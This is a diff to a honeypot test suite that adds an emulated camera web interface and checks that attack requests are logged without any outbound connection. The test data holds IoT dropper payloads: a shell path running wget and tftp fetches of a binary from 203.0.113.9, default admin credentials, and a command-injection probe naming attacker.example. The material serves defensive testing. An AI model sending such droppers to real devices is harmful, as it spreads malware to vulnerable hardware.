@@ -179,6 +179,7 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
                 {"plugin": "mqtt", "listen": loopback},
                 {"plugin": "coap", "listen": loopback},
                 {"plugin": "upnp", "listen": loopback},
+                {"plugin": "device-web", "listen": loopback, "settings": {"device": "camera"}},
             ]
         },
         base_dir=tmp_path,
@@ -376,6 +377,18 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
             )
             assert answer.startswith(b"HTTP/1.1 412")
 
+        # Device web interface: a dropper sent to a known flaw, and a test of an FTP server.
+        for target in (
+            b"/shell?cd+/tmp;wget+http://203.0.113.9/arm7;tftp+-g+-r+x+203.0.113.9",
+            b"/ftptest.cgi?server=attacker.example",
+        ):
+            answer = await http_exchange(
+                ports["device-web"]["tcp"],
+                b"GET " + target + b" HTTP/1.1\r\nHost: x\r\nConnection: close\r\n"
+                b"Authorization: Basic YWRtaW46YWRtaW4=\r\n\r\n",
+            )
+            assert answer.startswith(b"HTTP/1.1 200")
+
         # DNS: recursive queries for names outside the served zones.
         for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
             query = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + name + b"\x00\x01\x00\x01"
@@ -403,6 +416,8 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
     assert 'CONNECT protocols=RDP (no negotiation) cookie="msts=158400715.15629.0000"' in commands
     assert {"curl http://203.0.113.9/x", "wget http://203.0.113.9/payload"} <= commands
     assert "PUBLISH cmnd/tasmota/OtaUrl http://203.0.113.9/fw.bin" in commands
+    assert "cd /tmp;wget http://203.0.113.9/arm7;tftp -g -r x 203.0.113.9" in commands
+    assert "ping -c 4 attacker.example" in commands
     requests = {event.data["target"] for event in sink.of_type(EventType.REQUEST_RECEIVED)}
     assert "/firmware" in requests
     rules = {event.data["rule_id"] for event in sink.of_type(EventType.SERVICE_ENUMERATED)}
